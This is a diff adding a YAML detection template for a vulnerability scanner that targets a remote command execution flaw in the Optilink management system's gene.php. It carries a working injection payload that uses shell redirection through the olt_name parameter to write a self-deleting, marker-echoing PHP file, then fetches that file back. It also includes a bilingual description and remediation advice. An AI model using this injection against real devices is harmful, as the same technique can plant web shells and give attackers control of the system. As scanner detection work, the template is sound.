@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-optilink-gene-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/cgi/fsystem/gene.php?olt_op=1&olt_name=\"<?php%20echo%20ts7f3a9c2e8b1d4p6;unlink(__FILE__);?>\">4399ts4.php;"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "olt_name 参数拼入 shell 命令，借重定向写出仅回显标记且自删除的 PHP 文件"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/cgi/fsystem/4399ts4.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取落盘 PHP，验证代码被执行"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "ts7f3a9c2e8b1d4p6"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 82
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Optilink 管理系统 gene.php 远程命令执行（探测版）"
+    Description: |
+      Optilink 网管系统 /cgi/fsystem/gene.php 的 olt_name 参数未过滤即拼入系统命令，攻击者可借 shell 重定向将任意内容写入 Web 可解析目录实现代码执行。
+      判定依据（两步取回验证）：第 1 步通过注入写出仅 echo 固定标记 ts7f3a9c2e8b1d4p6 且执行后自删除的 PHP 文件，第 2 步 GET 回取；只有 PHP 真被解析并回显标记才命中，不在目标留下持久文件。
+    Solution: |
+      升级固件；对 olt_name 做严格白名单校验；Web 目录禁用写入与脚本解析。
+  en:
+    Name: "Optilink Management gene.php RCE (Probe)"
+    Description: |
+      The olt_name parameter of /cgi/fsystem/gene.php in the Optilink management system is concatenated into a shell command unsanitized; via redirection an attacker writes attacker-controlled content into a web-parseable directory.
+      Detection (two-step fetch-back): step 1 writes a PHP file that only echoes the fixed marker ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs it back; a hit requires the file to actually execute, and no persistent file remains.
+    Solution: |
+      Upgrade firmware; whitelist olt_name; disable write and script execution in web directories.
